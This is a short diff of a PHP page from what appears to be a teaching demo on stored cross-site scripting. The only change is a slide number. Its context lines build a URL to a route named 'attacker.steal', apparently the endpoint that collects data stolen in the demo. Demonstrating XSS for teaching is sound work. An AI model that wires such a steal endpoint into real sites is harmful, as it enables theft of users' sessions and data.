@@ -4,7 +4,7 @@
 /** @var \App\Models\Comment[] $comments */
 
 $title = 'XSS – stored';
-$slide = '17';
+$slide = '55';
 require __DIR__ . '/../_Partials/header.php';
 
 $stealUrl = $link->url('attacker.steal', [], true);
